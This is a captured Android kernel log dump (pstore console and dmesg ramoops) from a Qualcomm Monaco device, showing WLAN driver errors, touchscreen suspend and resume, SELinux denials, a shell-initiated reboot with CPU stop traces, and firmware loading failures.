+[-] PS| [   30.227197][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 521 (/system/bin/servicemanager)
+[-] PS| [   30.666384][  T917] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   30.838176][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 521 (/system/bin/servicemanager)
+[-] PS| [   31.227211][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 521 (/system/bin/servicemanager)
+[-] PS| [   31.267364][  T917] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   31.868326][  T917] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   33.228885][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 521 (/system/bin/servicemanager)
+[-] PS| [   33.840216][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 521 (/system/bin/servicemanager)
+[-] PS| [   34.053548][   T68] icnss2_qmi: Invalid Hang Data details, Offset:0x0, Length:0x0
+[-] PS| [   35.895821][    T8] wlan_pld:pld_get_user_msi_assignment:2241:: Not supported on type 1
+[-] PS| [   35.895845][    T8] [kworke][0x34f774b0499c][15:07:19.445586] qca_cld3_wlan: [8:E:TXRX] hif_print_hal_shadow_register_cfg: CONFIG_SHADOW_V2 not defined
+[-] PS| [   36.151709][    T8] [kworke][0x34f774fb3f6f][15:07:19.701450] qca_cld3_wlan: [8:E:QDF] __cds_get_context: Module ID 66 context is Null (via hdd_update_ol_config)
+[-] PS| [   36.155301][    T8] [kworke][0x34f774fc4ccd][15:07:19.705041] qca_cld3_wlan: [8:E:QDF] __cds_get_context: Module ID 66 context is Null (via cds_open)
+[-] PS| [   36.159997][    T8] [kworke][0x34f774fdac85][15:07:19.709732] qca_cld3_wlan: [8:F:WMA] WMA --> wmi_unified_attach - success
+[-] PS| [   36.176576][    T8] [kworke][0x34f775028820][15:07:19.726313] qca_cld3_wlan: [8:E:QDF] htc_wait_target: Target Ready! TX resource : 2 size:2184, MaxMsgsPerHTCBundle = 1
+[-] PS| [   36.176608][    T8] [kworke][0x34f775028ae8][15:07:19.726349] qca_cld3_wlan: [8:E:QDF] htc_setup_target_buffer_assignments: SVS Index : 1 TX : 0x100 : alloc:2
+[-] PS| [   36.180710][   T10] [kworke][0x34f77503be75][15:07:19.730450] qca_cld3_wlan: [10:E:QDF] Cannot malloc 0 bytes @ policy_mgr_init_dbs_hw_mode:1566
+[-] PS| [   36.181282][   T10] [kworke][0x34f77503e960][15:07:19.731022] qca_cld3_wlan: [10:E:WMA] wma_update_supported_bands: wrong supported band
+[-] PS| [   36.181424][   T10] [kworke][0x34f77503f411][15:07:19.731165] qca_cld3_wlan: [10:E:TIF] get_sar_flag: failed to parse sar falg
+[-] PS| [   36.181446][   T10] [kworke][0x34f77503f5cb][15:07:19.731188] qca_cld3_wlan: [10:E:TIF] init_deinit_populate_twt_cap_ext2: Extraction of twt capability failed
+[-] PS| [   36.181464][   T10] [kworke][0x34f77503f71e][15:07:19.731206] qca_cld3_wlan: [10:E:TIF] init_deinit_populate_dbs_or_sbs_cap_ext2: Extraction of twt capability failed
+[-] PS| [   36.181524][   T10] [kworke][0x34f77503fb93][15:07:19.731265] qca_cld3_wlan: [10:E:QDF] copy_fw_abi_version_tlv: copy_fw_abi_version_tlv: INIT_CMD version: 1, 0, 0x5f414351, 0x4c4d, 0x0, 0x0
+[-] PS| [   36.198242][ T1481] [kworke][0x34f77508e15a][15:07:19.747982] qca_cld3_wlan: [1481:E:QDF] ready_extract_init_status_tlv: ready_extract_init_status_tlv:0
+[-] PS| [   36.199264][ T1481] [kworke][0x34f775092e11][15:07:19.749005] qca_cld3_wlan: [1481:E:HDD] __wlan_hdd_validate_mac_address: MAC is all zero (via hdd_update_tgt_cfg)
+[-] PS| [   36.217336][    T8] [kworke][0x34f7750e7960][15:07:19.767076] qca_cld3_wlan: [8:E:WMI] send_action_oui_cmd_tlv: Invalid action id
+[-] PS| [   36.219730][    T8] [kworke][0x34f7750f2cf4][15:07:19.769470] qca_cld3_wlan: [8:E:QDF] Cannot malloc 0 bytes @ hdd_init_channel_avoidance:12616
+[-] PS| [   39.839080][ T2278] bt_gpio_sw_ctrl not configured
+[-] PS| [   46.305692][    T8] [kworke][0x34f7809a0c13][15:07:29.855432] qca_cld3_wlan: [8:E:WMI] wmi_unified_unregister_event_handler: event handler is not registered: evt id 0x1d01a
+[-] PS| [   46.308209][ T1757] [schedu][0x34f7809ac8c2][15:07:29.857948] qca_cld3_wlan: [1757:E:SYS] Processing SYS MC STOP
+[-] PS| [   47.760496][  T918] st21nfc_dev_read: i2c_master_recv returned -107
+[-] PS| [   68.332260][  T482] bt541_ts_device[zinitix_panel_notifier_cb: 4103] [touch]zinitix_panel_notifier_cb(suspend) notif_type=1,last=255 now=1
+[-] PS| [   68.334558][  T482] bt541_ts_device 1-0020: bt541_ts_suspend start!
+[-] PS| [   68.388865][  T482] bt541_ts_device 1-0020: bt541_ts_suspend end 
+[-] PS| [   68.531570][  T482] bt541_ts_device[zinitix_panel_notifier_cb: 4103] [touch]zinitix_panel_notifier_cb(suspend) notif_type=1,last=1 now=1
+[-] PS| [   68.531609][  T482] bt541_ts_device[zinitix_panel_notifier_cb: 4118] do not do bt541_ts_suspend
+[-] PS| [   69.201850][ T2982] st21nfc_dev_write : i2c_master_send returned -107
+[-] PS| [   76.398252][    T0] msm_rpm_flush_requests: Error: more than 24 requests are buffered
+[-] PS| [  269.543054][  T482] bt541_ts_device[zinitix_panel_notifier_cb: 4082] Screen on took ,pannel power on,allow_tn_enable_flag=1,last=1 now=2
+[-] PS| [  269.567847][  T482] bt541_ts_device[zinitix_panel_notifier_cb: 4095] do not do bt541_ts_resume
+[-] PS| [  269.840513][  T482] bt541_ts_device[zinitix_panel_notifier_cb: 4082] Screen on took ,pannel power on,allow_tn_enable_flag=1,last=2 now=2
+[-] PS| [  269.840609][   T10] bt541_ts_device 1-0020: bt541_ts_resume start 
+[-] PS| [  270.019283][  T576] bt541_ts_device 1-0020: bt541_touch_work: Failed to occupy work lock
+[-] PS| [  270.120781][   T10] bt541_ts_device 1-0020: bt541_ts_resume end info->work_state=0
+[-] PS| [  270.678610][ T2982] st21nfc_dev_write : i2c_master_send returned -107
+[-] PS| [  421.452980][  T482] bt541_ts_device[zinitix_panel_notifier_cb: 4103] [touch]zinitix_panel_notifier_cb(suspend) notif_type=1,last=2 now=1
+[-] PS| [  421.458687][  T482] bt541_ts_device 1-0020: bt541_ts_suspend start!
+[-] PS| [  421.514917][  T482] bt541_ts_device 1-0020: bt541_ts_suspend end 
+[-] PS| [  421.658648][  T482] bt541_ts_device[zinitix_panel_notifier_cb: 4103] [touch]zinitix_panel_notifier_cb(suspend) notif_type=1,last=1 now=1
+[-] PS| [  421.658712][  T482] bt541_ts_device[zinitix_panel_notifier_cb: 4118] do not do bt541_ts_suspend
+[-] PS| [  421.765139][ T2982] st21nfc_dev_write : i2c_master_send returned -107
+[-] PS| [ 1253.463485][  T334] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [ 1253.528248][ T1054] [vndbin][0x34fce628872e][15:27:37.077980] qca_cld3_wlan: [1054:E:QDF] __cds_get_context: Module ID 61 context is Null (via wlan_hdd_pld_uevent)
+[-] PS| [ 1253.528348][ T1054] [vndbin][0x34fce6288f13][15:27:37.078085] qca_cld3_wlan: [1054:E:QDF] __cds_get_context: Module ID 61 context is Null (via hdd_pld_request_bus_bandwidth)
+[-] PS| [ 1253.528364][ T1054] [vndbin][0x34fce628905a][15:27:37.078102] qca_cld3_wlan: [1054:E:QDF] __cds_get_context: Module ID 71 context is Null (via hdd_pld_request_bus_bandwidth)
+[-] PS| [ 1253.545381][ T1054] qcom_q6v5_pas ab00000.remoteproc-adsp: failed to receive modem ssr before_shutdown event. response result: 1
+[-] PS| [ 1253.545424][ T1054] qcom_q6v5_pas ab00000.remoteproc-adsp: Retrying legacy EVENT_REQ
+[-] PS| [ 1253.583514][  T482] bt541_ts_device[zinitix_panel_notifier_cb: 4122] [touch]zinitix_panel_notifier_cb(DRM_PANEL_EVENT_FPS_CHANGE)+
+[-] PS| [ 1253.583950][  T482] tag mismatch entry->tag:1 tag:2
+[-] PS| [ 1253.943350][  T334] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [ 1253.955826][  T316] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [ 1253.956226][  T316] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [ 1253.956376][  T316] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [ 1253.956623][  T316] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [ 1253.956729][  T316] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [ 1253.956935][  T316] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [ 1253.957047][  T316] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [ 1253.957156][  T316] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [ 1253.957245][  T316] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [ 1253.957426][  T316] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [ 1254.023211][    T8] [kworke][0x34fce6b98982][15:27:37.572944] qca_cld3_wlan: [8:E:QDF] __cds_get_context: Module ID 61 context is Null (via wlan_hdd_pld_uevent)
+[-] PS| [ 1254.080745][ T1054] qcom_q6v5_pas ab00000.remoteproc-adsp: failed to receive modem ssr after_shutdown event. response result: 1
+[-] PS| [ 1254.080794][ T1054] qcom_q6v5_pas ab00000.remoteproc-adsp: Retrying legacy EVENT_REQ
+[-] PS| [ 1255.725074][T27361] dwc3 4e00000.dwc3: request 0000000000000000 was not queued to ep0out
+[-] PS| [ 1261.448157][    T1] sysrq: Kill All Tasks
+[-] PS| [ 1261.450072][    T1] init: sync() after umount...
+[-] PS| [ 1261.450391][    T1] init: sync() after umount took0ms
+[-] PS| [ 1261.458305][  T139] printk: ueventd: 238 output lines suppressed due to ratelimiting
+[-] PS| [ 1261.461563][ T1046] printk: rmt_storage: 4 output lines suppressed due to ratelimiting
+[-] PS| [ 1261.464701][  T898] adsprpc: fastrpc_pm_relax: ch type 1, tgid 584
+[-] PS| [ 1261.552174][    T1] QDL: qcom_dload_reboot:  cmd shell, 0
+[-] PS| [ 1261.552225][    T1] QDL: set_download_mode: mode = 0
+[-] PS| [ 1261.556116][    T1] bt541_ts_device 1-0020: bt541_ts_shutdown++
+[-] PS| [ 1261.556260][    T1] bt541_ts_device[zinitix_shutdown_power_control: 1312] zinitix_shutdown_power down success
+[-] PS| [ 1261.556277][    T1] bt541_ts_device 1-0020: bt541_ts_shutdown--
+[-] PS| [ 1261.556681][    T1] arm-smmu 59a0000.kgsl-smmu: disabling translation
+[-] PS| [ 1261.596564][    T1] msm_geni_serial 4a94000.qcom,qup_uart: msm_geni_serial_driver_shutdown called 1
+[-] PS| [ 1261.608978][    T1] msm_geni_serial 4a94000.qcom,qup_uart: msm_geni_serial_remove driver removed 1
+[-] PS| [ 1261.609116][    T1] arm-smmu c600000.apps-smmu: disabling translation
+[-] PS| [ 1261.612567][    T1] reboot: Restarting system with command 'shell'
+[-] PS| [ 1261.612640][    C3] VendorHooks: CPU3: stopping
+[-] PS| [ 1261.612660][    C3] CPU: 3 PID: 0 Comm: swapper/3 Tainted: G           OE     5.15.144-android13-8-gc8ae98590581-ab151 #1
+[-] PS| [ 1261.612677][    C3] Hardware name: Qualcomm Technologies, Inc. Monaco IDP V1.0 (DT)
+[-] PS| [ 1261.612689][    C3] pstate: 20400005 (nzCv daif +PAN -UAO -TCO -DIT -SSBS BTYPE=--)
+[-] PS| [ 1261.612705][    C3] pc : cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [ 1261.612730][    C3] lr : cpuidle_enter_state+0x790/0x87c
+[-] PS| [ 1261.612745][    C3] sp : ffffffc008213d40
+[-] PS| [ 1261.612754][    C3] x29: ffffffc008213d80 x28: 000000000682aaab x27: 000000000025d165
+[-] PS| [ 1261.612781][    C3] x26: 000034f74b9ca759 x25: 0000000000000015 x24: 00ffffffffffffff
+[-] PS| [ 1261.612800][    C3] x23: 0000000000000003 x22: 000034fcef690069 x21: ffffff8007134940
+[-] PS| [ 1261.612820][    C3] x20: ffffff806f2de240 x19: ffffff80031c1200 x18: ffffffc0080f9020
+[-] PS| [ 1261.612840][    C3] x17: ffffff806f2d23e8 x16: 000001264cfc7b00 x15: ffffff806f2d2b88
+[-] PS| [ 1261.612860][    C3] x14: 0000000000000017 x13: 0000000000000000 x12: 0000000000000017
+[-] PS| [ 1261.612879][    C3] x11: 0000000000000000 x10: 000000000003eef0 x9 : ffffffec61659500
+[-] PS| [ 1261.612898][    C3] x8 : 00000000000000e0 x7 : 00000125bdb80307 x6 : ffffffec59ef6000
+[-] PS| [ 1261.612917][    C3] x5 : 0000000000000001 x4 : 0000000000000001 x3 : 000000000012d12d
+[-] PS| [ 1261.612935][    C3] x2 : ffffff806f2de240 x1 : 0000000000000000 x0 : 0000000000000000
+[-] PS| [ 1261.612955][    C3] Call trace:
+[-] PS| [ 1261.612966][    C3]  cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [ 1261.612980][    C3]  do_idle+0x300/0x598
+[-] PS| [ 1261.612995][    C3]  cpu_startup_entry+0x84/0x90
+[-] PS| [ 1261.613008][    C3]  secondary_start_kernel+0x294/0x314
+[-] PS| [ 1261.613024][    C3]  __secondary_switched+0x9c/0xa0
+[-] PS| [ 1261.613044][    C1] VendorHooks: CPU1: stopping
+[-] PS| [ 1261.613057][    C1] CPU: 1 PID: 0 Comm: swapper/1 Tainted: G           OE     5.15.144-android13-8-gc8ae98590581-ab151 #1
+[-] PS| [ 1261.613072][    C1] Hardware name: Qualcomm Technologies, Inc. Monaco IDP V1.0 (DT)
+[-] PS| [ 1261.613084][    C1] pstate: 20400005 (nzCv daif +PAN -UAO -TCO -DIT -SSBS BTYPE=--)
+[-] PS| [ 1261.613098][    C1] pc : cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [ 1261.613112][    C1] lr : cpuidle_enter_state+0x790/0x87c
+[-] PS| [ 1261.613124][    C1] sp : ffffffc0080f3d40
+[-] PS| [ 1261.613134][    C1] x29: ffffffc0080f3d80 x28: 000000000682aaab x27: 000000000025d165
+[-] PS| [ 1261.613154][    C1] x26: 000034f74b9ca759 x25: 0000000000000015 x24: 00ffffffffffffff
+[-] PS| [ 1261.613174][    C1] x23: 0000000000000001 x22: 000034fcef69005a x21: ffffff8007134940
+[-] PS| [ 1261.613193][    C1] x20: ffffff806f2a4240 x19: ffffff80031c2400 x18: ffffffc0080f5020
+[-] PS| [ 1261.613211][    C1] x17: ffffff806f2983e8 x16: 000001264cbf7200 x15: 000001264cbf7200
+[-] PS| [ 1261.613231][    C1] x14: 0000000000000017 x13: 0000000000000000 x12: 0000000000000017
+[-] PS| [ 1261.613249][    C1] x11: 0000000000000000 x10: 0000000000048490 x9 : ffffffec61659500
+[-] PS| [ 1261.613268][    C1] x8 : 00000000000000e0 x7 : 00000125badb9707 x6 : ffffffec59ef6000
+[-] PS| [ 1261.613287][    C1] x5 : 0000000000000001 x4 : 0000000000000001 x3 : 0000000000050209
+[-] PS| [ 1261.613305][    C1] x2 : ffffff806f2a4240 x1 : 0000000000000000 x0 : 0000000000000000
+[-] PS| [ 1261.613325][    C1] Call trace:
+[-] PS| [ 1261.613334][    C1]  cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [ 1261.613348][    C1]  do_idle+0x300/0x598
+[-] PS| [ 1261.613360][    C1]  cpu_startup_entry+0x84/0x90
+[-] PS| [ 1261.613374][    C1]  secondary_start_kernel+0x294/0x314
+[-] PS| [ 1261.613386][    C1]  __secondary_switched+0x9c/0xa0
+[-] PS| [ 1261.613401][    C2] VendorHooks: CPU2: stopping
+[-] PS| [ 1261.613414][    C2] CPU: 2 PID: 0 Comm: swapper/2 Tainted: G           OE     5.15.144-android13-8-gc8ae98590581-ab151 #1
+[-] PS| [ 1261.613430][    C2] Hardware name: Qualcomm Technologies, Inc. Monaco IDP V1.0 (DT)
+[-] PS| [ 1261.613441][    C2] pstate: 20400005 (nzCv daif +PAN -UAO -TCO -DIT -SSBS BTYPE=--)
+[-] PS| [ 1261.613455][    C2] pc : cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [ 1261.613470][    C2] lr : cpuidle_enter_state+0x790/0x87c
+[-] PS| [ 1261.613484][    C2] sp : ffffffc00820bd40
+[-] PS| [ 1261.613493][    C2] x29: ffffffc00820bd80 x28: 000000000682aaab x27: 000000000025d165
+[-] PS| [ 1261.613513][    C2] x26: 000034f74b9ca759 x25: 0000000000000015 x24: 00ffffffffffffff
+[-] PS| [ 1261.613533][    C2] x23: 0000000000000002 x22: 000034fcef690066 x21: ffffff8007134940
+[-] PS| [ 1261.613552][    C2] x20: ffffff806f2c1240 x19: ffffff80031c0000 x18: ffffffc0080f7020
+[-] PS| [ 1261.613570][    C2] x17: ffffff806f2b53e8 x16: 000001264cfc7b00 x15: 000001264cfc7b00
+[-] PS| [ 1261.613589][    C2] x14: 0000000000000017 x13: 0000000000000000 x12: 0000000000000017
+[-] PS| [ 1261.613609][    C2] x11: 0000000000000000 x10: 000000000003557c x9 : ffffffec61659500
+[-] PS| [ 1261.613627][    C2] x8 : 00000000000000e0 x7 : 00000125bbcfbb07 x6 : ffffffec59ef6000
+[-] PS| [ 1261.613645][    C2] x5 : 0000000000000001 x4 : 0000000000000001 x3 : 000000000012b66d
+[-] PS| [ 1261.613664][    C2] x2 : ffffff806f2c1240 x1 : 0000000000000000 x0 : 0000000000000000
+[-] PS| [ 1261.613683][    C2] Call trace:
+[-] PS| [ 1261.613692][    C2]  cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [ 1261.613706][    C2]  do_idle+0x300/0x598
+[-] PS| [ 1261.613717][    C2]  cpu_startup_entry+0x84/0x90
+[-] PS| [ 1261.613729][    C2]  secondary_start_kernel+0x294/0x314
+[-] PS| [ 1261.613742][    C2]  __secondary_switched+0x9c/0xa0
+[-] pstore: /sys/fs/pstore/console-ramoops-0 tail done (400 of 569 lines)
+[-] pstore: /sys/fs/pstore/dmesg-ramoops-0 -> 65535 bytes, dumping tail
+[-] PS| <36>[   13.749948][  T569] type=1400 audit(3030127.059:24): avc: denied { write } for comm="init.qcom.usb.s" name="uvc.2" dev="configfs" ino=21460 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.774679][  T569] type=1400 audit(3030127.083:25): avc: denied { write } for comm="mkdir" name="header" dev="configfs" ino=21462 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.800285][  T569] type=1400 audit(3030127.107:26): avc: denied { write } for comm="ln" name="fs" dev="configfs" ino=21471 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.825933][  T569] type=1400 audit(3030127.135:27): avc: denied { write } for comm="ln" name="ss" dev="configfs" ino=21472 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.851346][  T569] type=1400 audit(3030127.159:28): avc: denied { write } for comm="mkdir" name="uncompressed" dev="configfs" ino=21475 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.876981][  T569] type=1400 audit(3030127.183:29): avc: denied { write } for comm="mkdir" name="mjpeg" dev="configfs" ino=21476 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.903035][  T569] type=1400 audit(3030127.211:30): avc: denied { write } for comm="mkdir" name="streaming" dev="configfs" ino=21473 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.928851][  T569] type=1400 audit(3030127.235:31): avc: denied { write } for comm="mkdir" name="header" dev="configfs" ino=21474 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <15>[   16.920813][  T798] LibBpfLoader: Loading optional ELF object /apex/com.android.tethering/etc/bpf/test.o with license Apache 2.0
+[-] PS| <14>[   16.921026][  T798] LibBpfLoader: Section bpfloader_min_ver value is 2 [0x2]
+[-] PS| <14>[   16.921169][  T798] LibBpfLoader: Section bpfloader_max_ver value is 65536 [0x10000]
+[-] PS| <14>[   16.921307][  T798] LibBpfLoader: Section size_of_bpf_map_def value is 116 [0x74]
+[-] PS| <14>[   16.921447][  T798] LibBpfLoader: Section size_of_bpf_prog_def value is 92 [0x5c]
+[-] PS| <14>[   16.921464][  T798] LibBpfLoader: BpfLoader version 0x00013 processing ELF object /apex/com.android.tethering/etc/bpf/test.o with ver [0x00002,0x10000)
+[-] PS| <15>[   16.922624][  T798] LibBpfLoader: Loaded code section 3 (xdp_drop_ipv4_udp_ether)
+[-] PS| <15>[   16.923148][  T798] LibBpfLoader: Adding section 3 to cs list
+[-] PS| <15>[   16.924920][  T798] LibBpfLoader: Couldn't find section btf_min_bpfloader_ver (defaulting to 0 [0x0]).
+[-] PS| <15>[   16.925073][  T798] LibBpfLoader: Couldn't find section btf_min_kernel_ver (defaulting to 0 [0x0]).
+[-] PS| <4>[   17.525393][  T798] printk: bpfloader: 1650 output lines suppressed due to ratelimiting
+[-] PS| <14>[   17.525754][    T1] init: Service 'bpfloader' (pid 798) exited with status 0 waiting took 0.645000 seconds
+[-] PS| <14>[   17.525791][    T1] init: Sending signal 9 to service 'bpfloader' (pid 798) process group...
+[-] PS| <14>[   17.526049][    T1] libprocessgroup: Successfully killed process cgroup uid 0 pid 798 in 0ms
+[-] PS| <14>[   17.527170][    T1] init: processing action (ro.crypto.state=encrypted && ro.crypto.type=file && zygote-start) from (/system/etc/init/hw/init.rc:1045)
+[-] PS| <14>[   17.527226][    T1] init: start_waiting_for_property("odsign.verification.done", "1"): already set
+[-] PS| <14>[   17.527348][    T1] init: Command 'exec_start update_verifier_nonencrypted' action=ro.crypto.state=encrypted && ro.crypto.type=file && zygote-start (/system/etc/init/hw/init.rc:1048) took 0ms and failed: Service not found
+[-] PS| <14>[   17.529946][    T1] init: starting service 'statsd'...
+[-] PS| <14>[   17.530570][    T1] init: Created socket '/dev/socket/statsdw', mode 222, user 1066, group 1066
+[-] PS| <14>[   17.536807][    T1] init: starting service 'netd'...
+[-] PS| <14>[   17.537513][    T1] init: Created socket '/dev/socket/dnsproxyd', mode 660, user 0, group 3003
+[-] PS| <6>[   17.551645][  T139] qcom rproc: ab00000.remoteproc-adsp: recovery enabled
+[-] PS| <6>[   17.553071][  T139] qcom rproc: 6080000.remoteproc-mss: recovery enabled
+[-] PS| <6>[   17.554029][  T139] qcom rproc: soc:qcom,rproc-slate: recovery enabled
+[-] PS| <3>[   17.555203][  T139] QDL: msm_enable_dump_mode: enable = 0
+[-] PS| <3>[   17.555239][  T139] QDL: set_download_mode: mode = 0
+[-] PS| <6>[   17.557061][  T346] remoteproc remoteproc0: powering up ab00000.remoteproc-adsp
+[-] PS| <4>[   17.557132][  T346] remoteproc remoteproc0: Direct firmware load for adsp.mdt failed with error -2
+[-] PS| <4>[   17.557141][  T346] remoteproc remoteproc0: Falling back to sysfs fallback for: adsp.mdt
+[-] PS| <14>[   17.562816][  T814] ueventd: firmware: loading 'adsp.mdt' for '/devices/platform/soc/ab00000.remoteproc-adsp/remoteproc/remoteproc0/adsp.mdt'
+[-] PS| <14>[   17.566921][  T814] ueventd: loading /devices/platform/soc/ab00000.remoteproc-adsp/remoteproc/remoteproc0/adsp.mdt took 4ms
+[-] PS| <6>[   17.567424][  T346] remoteproc remoteproc0: Booting fw image adsp.mdt, size 5332
+[-] PS| <6>[   17.568268][  T346] adsprpc: fastrpc_restart_notifier_cb: subsystem lpass is about to start
+[-] PS| <3>[   17.568402][  T346] slatecom_dev:slatecom-rpmsg is not probed yet, waiting for it to be probed
+[-] PS| <4>[   17.573719][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b01 failed with error -2
+[-] PS| <4>[   17.573741][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b01
+[-] PS| <14>[   17.578353][  T817] ueventd: firmware: loading 'adsp.b01' for '/devices/platform/soc/ab00000.remoteproc-adsp/firmware/adsp.b01'
+[-] PS| <14>[   17.581902][  T817] ueventd: loading /devices/platform/soc/ab00000.remoteproc-adsp/firmware/adsp.b01 took 3ms
+[-] PS| <11>[   17.597523][  T608] ueventd: firmware: could not find firmware for regulatory.db
+[-] PS| <11>[   17.597580][  T608] ueventd: firmware: attempted /etc/firmware/regulatory.db, open failed: No such file or directory
+[-] PS| <11>[   17.597606][  T608] ueventd: firmware: attempted /odm/firmware/regulatory.db, open failed: No such file or directory
+[-] PS| <11>[   17.597630][  T608] ueventd: firmware: attempted /vendor/firmware/regulatory.db, open failed: No such file or directory
+[-] PS| <11>[   17.597654][  T608] ueventd: firmware: attempted /firmware/image/regulatory.db, open failed: No such file or directory
+[-] PS| <11>[   17.597683][  T608] ueventd: firmware: attempted /vendor/firmware_mnt/image/regulatory.db, open failed: No such file or directory
+[-] PS| <6>[   17.598423][  T330] cfg80211: failed to load regulatory.db
+[-] PS| <4>[   17.603735][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b02 failed with error -2
+[-] PS| <4>[   17.604028][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b02
+[-] PS| <4>[   17.625079][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b03 failed with error -2
+[-] PS| <4>[   17.625105][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b03
+[-] PS| <4>[   17.635574][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b04 failed with error -2
+[-] PS| <4>[   17.635596][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b04
+[-] PS| <4>[   17.660546][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b05 failed with error -2
+[-] PS| <4>[   17.660569][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b05
+[-] PS| <4>[   17.685252][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b06 failed with error -2
+[-] PS| <4>[   17.685276][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b06
+[-] PS| <4>[   17.695828][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b07 failed with error -2
+[-] PS| <4>[   17.695849][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b07
+[-] PS| <4>[   17.706156][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b08 failed with error -2
+[-] PS| <4>[   17.706178][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b08
+[-] PS| <4>[   17.717520][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b09 failed with error -2
+[-] PS| <4>[   17.717541][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b09
+[-] PS| <4>[   17.726656][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b10 failed with error -2
+[-] PS| <4>[   17.726679][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b10
+[-] PS| <4>[   17.735774][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b12 failed with error -2
+[-] PS| <4>[   17.735797][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b12
+[-] PS| <4>[   17.745307][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b13 failed with error -2
+[-] PS| <4>[   17.745329][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b13
+[-] PS| <4>[   17.754008][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b14 failed with error -2
+[-] PS| <4>[   17.754030][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b14
+[-] PS| <4>[   17.763846][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b15 failed with error -2
+[-] PS| <4>[   17.764266][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b15
+[-] PS| <4>[   17.782686][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b16 failed with error -2
+[-] PS| <4>[   17.782712][  T346] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b16
